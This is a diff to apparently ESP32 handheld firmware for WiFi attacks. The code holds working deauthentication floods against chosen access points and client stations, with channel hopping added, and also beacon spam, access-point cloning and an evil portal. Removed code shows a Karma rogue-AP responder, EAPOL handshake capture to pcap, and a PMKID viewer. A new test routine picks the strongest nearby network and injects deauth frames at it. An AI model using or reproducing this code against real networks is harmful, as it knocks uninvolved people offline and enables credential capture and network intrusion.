@@ -30,6 +30,11 @@ static void wfInit() {
 static int wfScanList(bool hidden) {
   WiFi.scanDelete();
   int n = WiFi.scanNetworks(false, hidden, false, 300); // sync, 300ms/chan
+  if (n < 0) {
+    WiFi.scanDelete();
+    n = WiFi.scanNetworks(false, hidden, false, 300);
+  }
+  logf("[wf] scan n=%d", n);
   s_apN = n < 0 ? 0 : (n > WF_AP_MAX ? WF_AP_MAX : n);
   for (int i = 0; i < s_apN; i++) {
     memcpy(s_aps[i].bssid, WiFi.BSSID(i), 6);
@@ -119,19 +124,14 @@ static void wfScanView() {
 
 static uint8_t s_deauthFrame[26];
 static uint16_t s_seq = 0;
-static int8_t s_seqMode = -1;
-static bool injectFrame(uint8_t* f, int len) {
+// Inject one frame, return esp_err of last attempt.
+static esp_err_t injectFrame(const uint8_t* f, int len) {
   uint16_t s = s_seq++;
-  f[22] = (uint8_t)((s & 0x0F) << 4);
-  f[23] = (uint8_t)(s >> 4);
-  for (int t = 0; t < 2; t++) {
-    bool mode = (s_seqMode < 0) ? (bool)t : (bool)s_seqMode;
-    if (esp_wifi_80211_tx(WIFI_IF_AP, f, len, mode) == ESP_OK) {
-      if (s_seqMode < 0) { s_seqMode = t; logf("[inj] en_sys_seq=%d", t); }
-      return true;
-    }
-  }
-  return false;
+  uint8_t b[136];
+  memcpy(b, f, len);
+  b[22] = (uint8_t)((s & 0x0F) << 4);
+  b[23] = (uint8_t)(s >> 4);
+  return esp_wifi_80211_tx(WIFI_IF_AP, b, len, true);
 }
 static void buildDeauthTo(const uint8_t* bssid, const uint8_t* dst) {
   memset(s_deauthFrame, 0, sizeof s_deauthFrame);
@@ -154,6 +154,10 @@ static void wfApOnCh(int ch) {
   delay(80);
   s_apChCur = ch;
 }
+static void wfChHop(uint8_t& ch, uint32_t now, uint32_t hopMs) {
+  static uint32_t chAt = 0;
+  if (now - chAt >= hopMs) { esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE); ch = ch % 13 + 1; chAt = now; }
+}
 static void wfSpamPrintf(const char* fmt, ...) {
   va_list ap;
   va_start(ap, fmt);
@@ -175,7 +179,7 @@ static void wfDeauthSpam() {
     wfApOnCh(a.ch);
     buildDeauth(a.bssid);
     for (int k = 0; k < 16 && wfBusy && !wfStopRequested(); k++) {
-      if (injectFrame(s_deauthFrame, 26)) sent++;
+      if (injectFrame(s_deauthFrame, 26) == ESP_OK) sent++;
       delay(2);
     }
     wfSpamPrintf("AP %d/%d c%02d sent=%ld", i % n + 1, n, a.ch, sent);
@@ -193,19 +197,27 @@ static void wfDeauthTarget() {
   int idx = wfApListUi("DEAUTH TARGET", "turn=sel click=run long=back", false);
   if (idx < 0) return;
   ApInfo& a = s_aps[idx];
+  logf("[deauth] target '%s' ch%d rssi%d", a.ssid, a.ch, a.rssi);
   gfxHeader("DEAUTH TARGET");
   gfxRow(true, "%-15s c%02d %4d", a.ssid, a.ch, a.rssi);
-  gfxNote("inj AP on target ch long=stop");
+  gfxNote("hop ch1-13 flood long=stop");
   wfApOnCh(a.ch);
   buildDeauth(a.bssid);
   wfBeginBusy();
   long sent = 0;
+  uint8_t ch = 1;
+  uint32_t hopAt = millis();
   while (wfBusy && !wfStopRequested()) {
+    if (millis() - hopAt >= 300) {
+      esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
+      ch = ch % 13 + 1;
+      hopAt = millis();
+    }
     for (int k = 0; k < 32; k++) {
-      if (injectFrame(s_deauthFrame, 26)) sent++;
+      if (injectFrame(s_deauthFrame, 26) == ESP_OK) sent++;
       delay(2);
     }
-    wfSpamPrintf("sent=%ld ch%d", sent, a.ch);
+    wfSpamPrintf("sent=%ld ch%02d", sent, ch);
   }
   wfApOff();
   wfEndBusy();
@@ -284,15 +296,11 @@ static void wfEvilPortal() {
   gfxNote("STOP: portal off");
 }
 
-#define HS_MAX_FILES 8
 #define HS_Q_LEN 32
 #define HS_MAXLEN 160
 struct HsPkt { uint16_t len; uint32_t ms; uint8_t bssid[6]; uint8_t data[HS_MAXLEN]; };
 static volatile HsPkt s_hsQ[HS_Q_LEN];
 static volatile uint8_t s_hsW = 0, s_hsR = 0;
-static uint8_t s_hsBssid[HS_MAX_FILES][6];
-static File s_hsFile[HS_MAX_FILES];
-static int s_hsCount = 0;
 
 static void hsWritePcapHeader(File& f) {
   uint8_t gh[24] = { 0xd4,0xc3,0xb2,0xa1, 2,0,4,0, 0,0,0,0, 0,0,0,0, 0xff,0xff,0xff,0xff, 105,0,0,0 };
@@ -308,7 +316,6 @@ static void hsWritePcapRec(File& f, uint32_t ms, const uint8_t* d, uint16_t n) {
   f.write(d, n);
 }
 
-// ProbeReq=0x40, ProbeResp=0x50, Deauth=0xC0, Disassoc=0xA0, Auth=0xB0,
 #define SNIF_Q_LEN 24
 #define SNIF_MAXLEN 256
 struct SnifPkt { uint16_t len; uint32_t ms; uint8_t ch; int8_t rssi; uint8_t data[SNIF_MAXLEN]; };
@@ -322,7 +329,6 @@ static void snifMask(int cnt, ...) {
   va_end(ap);
 }
 static volatile uint32_t s_snPkts = 0;
-static volatile uint16_t s_snChUtil[14];
 
 static void IRAM_ATTR snifRxCb(void* buf, wifi_promiscuous_pkt_type_t type) {
   if (type != WIFI_PKT_MGMT && type != WIFI_PKT_DATA) return;
@@ -340,8 +346,6 @@ static void IRAM_ATTR snifRxCb(void* buf, wifi_promiscuous_pkt_type_t type) {
   s_snQ[s_snW].ch = p->rx_ctrl.channel;
   s_snQ[s_snW].rssi = p->rx_ctrl.rssi;
   s_snPkts++;
-  if (p->rx_ctrl.channel >= 1 && p->rx_ctrl.channel <= 13)
-    s_snChUtil[p->rx_ctrl.channel - 1]++;
   s_snW = w;
 }
 
@@ -361,7 +365,6 @@ static void snifRun(const char* title, uint32_t hopMs,
   tft.setCursor(0, 72);
   tft.print("hop ch1-13 long=stop");
   s_snW = s_snR = 0; s_snPkts = 0;
-  memset((void*)s_snChUtil, 0, sizeof s_snChUtil);
   esp_wifi_set_promiscuous_rx_cb(snifRxCb);
   esp_wifi_set_promiscuous(true);
   wfBeginBusy();
@@ -395,20 +398,6 @@ static void snifRun(const char* title, uint32_t hopMs,
   if (rf) { rf.close(); sdEndWork(); }
   wfEndBusy();
   logf("[snif] %s pkts=%lu", title, s_snPkts);
-}
-
-static void probeCb(const SnifPkt& pk) {
-  if (pk.len < 38) return;
-  for (int i = 36; i + 2 <= pk.len;) {
-    uint8_t tid = pk.data[i], tlen = pk.data[i + 1];
-    if (tid == 0 && tlen > 0 && i + 2 + tlen <= pk.len) {
-      char ssid[34]; int n = tlen > 32 ? 32 : tlen;
-      memcpy(ssid, pk.data + i + 2, n); ssid[n] = 0;
-      logf("[probe] '%s' rssi=%d", ssid, pk.rssi);
-      return;
-    }
-    i += 2 + tlen;
-  }
 }
 #define DA_MAX 12
 struct DaPair { uint8_t sa[6], da[6]; uint32_t n, t0, tLast; };
@@ -454,87 +443,7 @@ static void daLogWrite() {
   sdEndWork();
 }
 
-static void wfPacketMonitor() { snifMask(0); snifRun("PKT MONITOR", 100, nullptr, nullptr); }
-static void wfProbeSniff()     { snifMask(1, 0x40); snifRun("PROBE SNIFF", 150, probeCb, nullptr); }
-
 #define BEACON_MAX 128
-static uint8_t s_kframe[BEACON_MAX];
-static uint32_t s_kProbes = 0, s_kResp = 0;
-
-static void karmaPkt(const SnifPkt& pk, const uint8_t* bssid) {
-  if (pk.len < 38) return;
-  const uint8_t* src = pk.data + 10;
-  if ((src[0] & 0xC0) == 0xC0) return;
-  int ss = -1, sl = 0;
-  for (int i = 36; i + 2 <= pk.len;) {
-    uint8_t tid = pk.data[i], tlen = pk.data[i + 1];
-    if (tid == 0) { ss = i + 2; sl = tlen; break; }
-    i += 2 + tlen;
-  }
-  if (ss < 0 || sl == 0 || sl > 32) return;
-  s_kProbes++;
-  memset(s_kframe, 0, 46 + sl);
-  s_kframe[0] = 0x50; s_kframe[1] = 0x00;               // Probe Response
-  s_kframe[2] = 0x2C; s_kframe[3] = 0x00;               // duration
-  memcpy(s_kframe + 4, src, 6);
-  memcpy(s_kframe + 10, bssid, 6);                       // addr2 = BSSID
-  memcpy(s_kframe + 16, bssid, 6);                       // addr3 = BSSID
-  uint32_t us = micros();
-  memcpy(s_kframe + 24, &us, 4);
-  s_kframe[28] = (uint8_t)(millis() / 1000);
-  s_kframe[32] = 0x64; s_kframe[33] = 0x00;              // interval 100 TU
-  s_kframe[34] = 0x11; s_kframe[35] = 0x00;              // caps: ESS, open (karma)
-  s_kframe[36] = 0x00; s_kframe[37] = (uint8_t)sl;
-  memcpy(s_kframe + 38, pk.data + ss, sl);
-  int i = 38 + sl;
-  s_kframe[i++] = 0x01; s_kframe[i++] = 8;               // supported rates
-  static const uint8_t rates[8] = { 0x82,0x84,0x8b,0x96,0x0c,0x12,0x18,0x24 };
-  memcpy(s_kframe + i, rates, 8); i += 8;
-  if (injectFrame(s_kframe, i)) s_kResp++;
-}
-
-static void wfKarma() {
-  gfxHeader("KARMA AP");
-  if (!wfOk) { gfxNote("wifi fail"); return; }
-  uint8_t bssid[6];
-  WiFi.macAddress(bssid);
-  wfApOnCh(1);
-  tft.setTextFont(1);
-  tft.setTextColor(MAEL_INDIGO);
-  tft.setCursor(0, 72);
-  tft.print("hop ch1-13 long=stop");
-  s_kProbes = s_kResp = 0;
-  s_snW = s_snR = 0;
-  snifMask(1, 0x40);
-  esp_wifi_set_promiscuous_rx_cb(snifRxCb);
-  esp_wifi_set_promiscuous(true);
-  wfBeginBusy();
-  uint8_t ch = 1;
-  uint32_t chAt = millis(), shown = 0xFFFFFFFF;
-  while (wfBusy && !wfStopRequested()) {
-    if (millis() - chAt >= 1500) {
-      wfApOnCh(ch);
-      ch = ch % 13 + 1;
-      chAt = millis();
-    }
-    while (s_snR != s_snW) {
-      SnifPkt pk;
-      memcpy(&pk, (const void*)&s_snQ[s_snR], sizeof pk);
-      s_snR = (s_snR + 1) % SNIF_Q_LEN;
-      karmaPkt(pk, bssid);
-    }
-    if (s_kResp != shown) { gfxBig(24, 2, MAEL_INDIGO2, "%lu resp", s_kResp); shown = s_kResp; }
-    gfxRowAt(58, MAEL_INDIGO, "probes=%lu  ch%02d", s_kProbes, s_apChCur);
-    delay(2);
-  }
-  esp_wifi_set_promiscuous(false);
-  wfApOff();
-  wfEndBusy();
-  char b[40];
-  snprintf(b, sizeof b, "probes=%lu resp=%lu", s_kProbes, s_kResp);
-  gfxNote(b);
-  logf("[karma] %s", b);
-}
 static void wfDeauthSniff() {
   s_daN = 0;
   snifMask(2, 0xC0, 0xA0);
@@ -543,6 +452,7 @@ static void wfDeauthSniff() {
   char b[40]; snprintf(b, sizeof b, "pairs=%d  /logs/deauth.log", s_daN);
   gfxNote(b);
 }
+
 static void wfRawCapture() {
   char path[64];
   int i = 0;
@@ -552,54 +462,6 @@ static void wfRawCapture() {
     sdEndWork();
   } else { gfxHeader("RAW CAPTURE"); gfxNote("SD mount FAIL"); return; }
   snifMask(0); snifRun("RAW CAPTURE", 60, nullptr, path);
-}
-
-static void wfChanAnalyzer() {
-  gfxHeader("CHAN ANALYZER");
-  tft.setTextFont(1);
-  tft.setTextColor(MAEL_INDIGO);
-  tft.setCursor(0, 72);
-  tft.print("10s count ch1-13  long=stop");
-  snifMask(0);
-  s_snW = s_snR = 0; s_snPkts = 0;
-  memset((void*)s_snChUtil, 0, sizeof s_snChUtil);
-  esp_wifi_set_promiscuous_rx_cb(snifRxCb);
-  esp_wifi_set_promiscuous(true);
-  wfBeginBusy();
-  uint8_t ch = 1;
-  uint32_t chAt = 0, t0 = millis(), shown = 0xFFFFFFFF;
-  while (wfBusy && !wfStopRequested() && millis() - t0 < 10000) {
-    if (millis() - chAt >= 700) {
-      esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
-      ch = ch % 13 + 1;
-      chAt = millis();
-    }
-    while (s_snR != s_snW) { s_snR = (s_snR + 1) % SNIF_Q_LEN; }
-    uint32_t rem = 10 - (millis() - t0) / 1000;
-    if (rem != shown) { gfxBig(24, 2, MAEL_INDIGO2, "%lus left", rem); shown = rem; }
-    gfxRowAt(58, MAEL_INDIGO, "pkts=%lu  ch%02d", s_snPkts, ch);
-    delay(2);
-  }
-  esp_wifi_set_promiscuous(false);
-  wfEndBusy();
-  uint16_t mx = 1;
-  for (int i = 0; i < 13; i++) if (s_snChUtil[i] > mx) mx = s_snChUtil[i];
-  tft.fillRect(0, 16, 160, 56, MAEL_BG);
-  tft.setTextFont(1);
-  for (int i = 0; i < 13; i++) {
-    int col = i / 7, row = i % 7;
-    int w = (int)((uint32_t)s_snChUtil[i] * 6 / mx);
-    int x = col * 80;
-    int y = 16 + row * 8;
-    tft.fillRect(x, y, 80, 8, MAEL_BG);
-    tft.setCursor(x, y);
-    tft.setTextColor(MAEL_RED);
-    tft.printf("%2d%4u", i + 1, s_snChUtil[i]);
-    tft.setTextColor(MAEL_INDIGO2);
-    for (int k = 0; k < w; k++) tft.print('#');
-  }
-  logf("[chanutil] %u", s_snPkts);
-  for (int i = 0; i < 13; i++) logf("  ch%-2d %u", i + 1, s_snChUtil[i]);
 }
 
 struct StaInfo { uint8_t mac[6]; int8_t rssi; uint32_t seen; };
@@ -698,7 +560,7 @@ static void wfDeauthTargetSta() {
   esp_wifi_set_channel(a.ch, WIFI_SECOND_CHAN_NONE);
   wfStaCollect(10);
   int si = wfStaListUi("DEAUTH STA: PICK", "turn=sel click=run long=back", false);
-  if (si < 0) return;
+  if (si < 0) { wfApOff(); return; }
   gfxHeader("DEAUTH STA: RUN");
   gfxRow(true, "to %02X:%02X:%02X:%02X:%02X:%02X", s_stas[si].mac[0], s_stas[si].mac[1],
          s_stas[si].mac[2], s_stas[si].mac[3], s_stas[si].mac[4], s_stas[si].mac[5]);
@@ -709,7 +571,7 @@ static void wfDeauthTargetSta() {
   long sent = 0;
   while (wfBusy && !wfStopRequested()) {
     for (int k = 0; k < 32; k++) {
-      if (injectFrame(s_deauthFrame, 26)) sent++;
+      if (injectFrame(s_deauthFrame, 26) == ESP_OK) sent++;
       delay(2);
     }
     wfSpamPrintf("sent=%ld", sent);
@@ -841,95 +703,6 @@ static void wfPmkidSniff() {
   logf("[pmkid] stopped saved=%ld pk=%ld", saved, total);
 }
 
-#define PMKV_MAX 12
-struct PmkEntry { char ssid[34]; char ap[18]; char sta[18]; char pmk[33]; };
-static PmkEntry s_pmkv[PMKV_MAX];
-static int s_pmkvN = 0;
-
-static int pmkvLoad() {
-  s_pmkvN = 0;
-  if (!sdBeginWork()) return -1;
-  File f = SD.open("/handshakes/pmkid.22000", FILE_READ);
-  if (!f) { sdEndWork(); return -1; }
-  char ln[200];
-  int li = 0, ch;
-  while ((ch = f.read()) >= 0) {
-    if (ch == '\n' || li == 199) {
-      ln[li] = 0;
-      if (li > 4 && s_pmkvN < PMKV_MAX) {
-        char* sep = strstr(ln, "*:");
-        if (sep && sep - ln < 33 && strlen(sep) >= 12 + 1 + 12 + 1 + 8) {
-          PmkEntry& e = s_pmkv[s_pmkvN];
-          memcpy(e.ssid, ln, sep - ln); e.ssid[sep - ln] = 0;
-          char* p = sep + 2;
-          memcpy(e.ap, p, 12); e.ap[12] = 0; p += 13;
-          memcpy(e.sta, p, 12); e.sta[12] = 0; p += 13;
-          int k = 0;
-          while (p[k] && k < 32) k++;
-          memcpy(e.pmk, p, k); e.pmk[k] = 0;
-          s_pmkvN++;
-        }
-      }
-      li = 0;
-    } else if (li < 199) ln[li++] = (char)ch;
-  }
-  f.close();
-  sdEndWork();
-  return s_pmkvN;
-}
-
-static void wfPmkidView() {
-  gfxHeader("PMKID VIEW");
-  gfxNote("reading file...");
-  int n = pmkvLoad();
-  int sel = 0, drawn = -1;
-  for (;;) {
-    if (drawn != sel) {
-      gfxClearScreen();
-      tft.setTextFont(1);
-      tft.setTextColor(MAEL_RED);
-      tft.setCursor(0, 0);
-      tft.printf("PMKID  %d/%d", n > 0 ? sel + 1 : 0, n < 0 ? 0 : n);
-      gfxIcon(IC_KEY, (160 - 32) / 2, 8, 2, MAEL_RED);
-      if (n <= 0) {
-        tft.setTextColor(MAEL_INDIGO);
-        tft.setCursor(0, 44);
-        tft.print(n == 0 ? "file is empty" : "no pmkid.22000");
-      } else {
-        PmkEntry& e = s_pmkv[sel];
-        tft.setTextFont(2);
-        tft.setTextColor(MAEL_INDIGO2);
-        char ss[21]; snprintf(ss, sizeof ss, "%s", e.ssid);
-        int w = tft.textWidth(ss);
-        tft.setCursor(w > 160 ? 0 : (160 - w) / 2, 42);
-        tft.print(ss);
-        tft.setTextFont(1);
-        tft.setTextColor(MAEL_TEXT);
-        char d[40];
-        snprintf(d, sizeof d, "%c%c:%c%c:%c%c..> %c%c:%c%c:%c%c..",
-                 e.ap[0], e.ap[1], e.ap[2], e.ap[3], e.ap[4], e.ap[5],
-                 e.sta[0], e.sta[1], e.sta[2], e.sta[3], e.sta[4], e.sta[5]);
-        tft.setCursor((160 - tft.textWidth(d)) / 2, 58);
-        tft.print(d);
-        char pk[22]; snprintf(pk, sizeof pk, "%.16s...", e.pmk);
-        tft.setCursor((160 - tft.textWidth(pk)) / 2, 66);
-        tft.print(pk);
-      }
-      tft.setTextFont(1);
-      tft.setTextColor(MAEL_INDIGO);
-      tft.setCursor(0, 72);
-      tft.print("click=exit  long=exit");
-      drawn = sel;
-    }
-    int d = enc.ticks();
-    int ev = enc.poll();
-    if (n > 0 && d) sel = ((sel + d) % n + n) % n;
-    if (ev) return;
-    delay(20);
-  }
-}
-
-// ---------- 7. Beacon Spam / AP Clone ----------
 static uint8_t s_beacon[BEACON_MAX];
 static int s_beaconLen = 0;
 
@@ -965,16 +738,9 @@ static const char* const SPAM_SSIDS[] = {
   "FBI Surveillance Van", "Starlink", "Guest Network", "SpamBeacon", "TellMyWiFiLoveMe",
 };
 
-static void beaconSpamCore(int mode) {
-  gfxHeader(mode ? "BEACON SPAM LIST" : "BEACON SPAM RANDOM");
+static void wfBeaconSpamRandom() {
+  gfxHeader("BEACON RANDOM");
   if (!wfOk) { gfxNote("wifi fail"); return; }
-  int n = 0;
-  if (mode == 1) {
-    gfxNote("scan...");
-    n = wfScanList(true);
-    gfxRow(n > 0, "scan n=%d", n);
-    if (n <= 0) return;
-  }
   int sn = (int)(sizeof(SPAM_SSIDS) / sizeof(SPAM_SSIDS[0]));
   gfxNote("long=stop");
   wfBeginBusy();
@@ -982,17 +748,10 @@ static void beaconSpamCore(int mode) {
   int i = 0;
   uint8_t bssid[6];
   while (wfBusy && !wfStopRequested()) {
-    const char* ssid; int ch;
-    if (mode == 1) {
-      ApInfo& a = s_aps[i % n];
-      ssid = a.ssid; ch = a.ch;
-      memcpy(bssid, a.bssid, 6);
-    } else {
-      ssid = SPAM_SSIDS[i % sn];
-      ch = i % 13 + 1;
-      for (int k = 0; k < 6; k++) bssid[k] = (uint8_t)((i * 53 + k * 197 + 13) & 0xFE);
-      bssid[0] |= 0x02; // locally administered, unicast
-    }
+    const char* ssid = SPAM_SSIDS[i % sn];
+    int ch = i % 13 + 1;
+    for (int k = 0; k < 6; k++) bssid[k] = (uint8_t)((i * 53 + k * 197 + 13) & 0xFE);
+    bssid[0] |= 0x02;  // locally administered, unicast
     wfApOnCh(ch);
     buildBeacon(ssid, bssid, true);
     for (int k = 0; k < 8 && wfBusy && !wfStopRequested(); k++) {
@@ -1004,10 +763,8 @@ static void beaconSpamCore(int mode) {
   }
   wfApOff();
   wfEndBusy();
-  logf("[beacon] mode=%d sent=%ld", mode, sent);
+  logf("[beacon] sent=%ld", sent);
 }
-static void wfBeaconSpamRandom() { beaconSpamCore(0); }
-static void wfBeaconSpamList()   { beaconSpamCore(1); }
 
 static void wfApClone() {
   gfxHeader("AP CLONE");
@@ -1035,91 +792,63 @@ static void wfApClone() {
   logf("[clone] '%s' sent=%ld", a.ssid, sent);
 }
 
-static void IRAM_ATTR hsRxCb(void* buf, wifi_promiscuous_pkt_type_t type) {
-  wifi_promiscuous_pkt_t* p = (wifi_promiscuous_pkt_t*)buf;
-  int len = p->rx_ctrl.sig_len;
-  const uint8_t* f = p->payload;
-  if (len < 26) return;
-  uint8_t fc = f[0];
-  bool isData = (fc & 0x0C) == 0x08;
-  if (!isData) return;
-  const uint8_t* bssid = f + 16;
-  int hlen = ((fc & 0x80) ? 26 : 24); // +QoS
-  if (len < hlen + 14 + 4) return;
-  if (f[hlen + 6] == 0x88 && f[hlen + 7] == 0x8E) { // ethertype EAPOL
-    uint8_t w = (s_hsW + 1) % HS_Q_LEN;
-    if (w != s_hsR) {
-      uint16_t n = len > HS_MAXLEN ? HS_MAXLEN : len;
-      memcpy((void*)s_hsQ[s_hsW].data, f, n);
-      memcpy((void*)s_hsQ[s_hsW].bssid, bssid, 6);
-      s_hsQ[s_hsW].len = n;
-      s_hsQ[s_hsW].ms = millis();
-      s_hsW = w;
-    }
-  }
+// Headless AP list dump (serial "wscan"): same path as menu scan.
+static void wfScanTest() {
+  int n = wfScanList(true);
+  logf("[wscan] n=%d", n);
+  for (int i = 0; i < n; i++)
+    logf("[wscan] %d '%s' ch%d rssi%d", i, s_aps[i].ssid, s_aps[i].ch, s_aps[i].rssi);
 }
 
-static int hsFindOrCreate(const uint8_t* bssid) {
-  for (int i = 0; i < s_hsCount; i++)
-    if (memcmp(s_hsBssid[i], bssid, 6) == 0) return i;
-  if (s_hsCount >= HS_MAX_FILES) return -1;
-  int i = s_hsCount;
-  memcpy(s_hsBssid[i], bssid, 6);
-  char ssid[33]; strcpy(ssid, "?");
-  for (int a = 0; a < s_apN; a++)
-    if (memcmp(s_aps[a].bssid, bssid, 6) == 0) { strcpy(ssid, s_aps[a].ssid); break; }
-  for (char* c = ssid; *c; c++)
-    if (!(isalnum((unsigned char)*c) || *c == '_' || *c == '-')) *c = '_';
-  char path[80];
-  snprintf(path, sizeof path, "/handshakes/%s_%02X%02X%02X%02X%02X%02X.pcap",
-           ssid, bssid[0], bssid[1], bssid[2], bssid[3], bssid[4], bssid[5]);
-  File f = SD.open(path, FILE_APPEND);
-  if (!f) return -1;
-  if (f.size() == 0) hsWritePcapHeader(f);
-  s_hsFile[i] = f;
-  s_hsCount++;
-  logf("[hs] file %s", path);
-  return i;
-}
-
-static void wfHandshakeSniff() {
-  gfxHeader("WIFI HSNIFF");
-  gfxNote("pre-scan (ssid names)...");
-  int cached = wfScanList(true);
-  if (!sdBeginWork()) { gfxNote("SD mount FAIL"); return; }
-  gfxRow(cached > 0, "nets cached=%d", cached);
-  gfxNote("promisc ch1-13 long=stop");
-  esp_wifi_set_promiscuous_rx_cb(hsRxCb);
-  esp_wifi_set_promiscuous(true);
-  wfBeginBusy();
-  long total = 0;
-  uint8_t ch = 1;
-  uint32_t chAt = 0;
-  while (wfBusy && !wfStopRequested()) {
-    if (millis() - chAt >= 300) {
-      esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
-      ch = ch % 13 + 1;
-      chAt = millis();
-    }
-    while (s_hsR != s_hsW) {
-      HsPkt pk;
-      memcpy(&pk, (const void*)&s_hsQ[s_hsR], sizeof pk);
-      s_hsR = (s_hsR + 1) % HS_Q_LEN;
-      int i = hsFindOrCreate(pk.bssid);
-      if (i >= 0 && s_hsFile[i]) {
-        hsWritePcapRec(s_hsFile[i], pk.ms, pk.data, pk.len);
-        s_hsFile[i].flush();
-      }
-      total++;
-    }
-    wfSpamPrintf("eapol=%ld nets=%d ch%d", total, s_hsCount, ch);
+// Headless injection matrix (serial "dtest"): which FC the driver accepts.
+static void dtry(const char* tag, wifi_interface_t ifx, const uint8_t* f, int len, bool sysSeq) {
+  long sent = 0;
+  esp_err_t last = ESP_OK;
+  uint8_t b[136];
+  for (int k = 0; k < 20; k++) {
+    uint16_t s = s_seq++;
+    memcpy(b, f, len);
+    b[22] = (uint8_t)((s & 0x0F) << 4);
+    b[23] = (uint8_t)(s >> 4);
+    last = esp_wifi_80211_tx(ifx, b, len, sysSeq);
+    if (last == ESP_OK) sent++;
     delay(2);
   }
-  esp_wifi_set_promiscuous(false);
-  for (int i = 0; i < s_hsCount; i++) if (s_hsFile[i]) { s_hsFile[i].close(); s_hsFile[i] = File(); }
-  s_hsCount = 0; s_hsW = s_hsR = 0;
-  sdEndWork();
-  wfEndBusy();
-  gfxNote("STOP: files on /handshakes");
-  logf("[hs] stopped eapol=%ld", total);
+  logf("[dtest] %s sent=%ld/20 err=0x%x", tag, sent, last);
+}
+
+static void wfDeauthTest() {
+  esp_log_level_set("wifi", ESP_LOG_NONE);
+  logf("[dtest] scan...");
+  int n = wfScanList(true);
+  if (n <= 0) { logf("[dtest] no APs"); return; }
+  int best = 0;
+  for (int i = 1; i < n; i++) if (s_aps[i].rssi > s_aps[best].rssi) best = i;
+  ApInfo& a = s_aps[best];
+  logf("[dtest] target '%s' ch%d rssi%d", a.ssid, a.ch, a.rssi);
+  wfApOnCh(a.ch);
+  uint8_t ourMac[6];
+  char mb[18];
+  snprintf(mb, sizeof mb, "%s", WiFi.softAPmacAddress().c_str());
+  for (int k = 0; k < 6; k++) ourMac[k] = (uint8_t)strtoul(mb + k * 3, nullptr, 16);
+  logf("[dtest] ourMAC %s", mb);
+  static const uint8_t bcast[6] = { 0xFF,0xFF,0xFF,0xFF,0xFF,0xFF };
+  uint8_t f[136];
+  int len;
+  auto mgmt = [&](uint8_t fc0, uint8_t flags, const uint8_t* a1, const uint8_t* a2, const uint8_t* a3, int bodyLen) {
+    memset(f, 0, sizeof f);
+    f[0] = fc0; f[1] = flags; f[2] = 0x3A; f[3] = 0x01;
+    memcpy(f + 4, a1, 6); memcpy(f + 10, a2, 6); memcpy(f + 16, a3, 6);
+    len = 24 + bodyLen;
+  };
+  mgmt(0xC0, 0x02, bcast, a.bssid, a.bssid, 2);
+  f[24] = 0x02;
+  dtry("deauth-fds seq0", WIFI_IF_AP, f, len, false);
+  dtry("deauth-fds seq1", WIFI_IF_AP, f, len, true);
+  mgmt(0xC0, 0, bcast, a.bssid, a.bssid, 2);
+  f[24] = 0x02;
+  dtry("deauth     seq0", WIFI_IF_AP, f, len, false);
+  dtry("deauth     seq1", WIFI_IF_AP, f, len, true);
+  wfApOff();
+  logf("[dtest] done");
 }
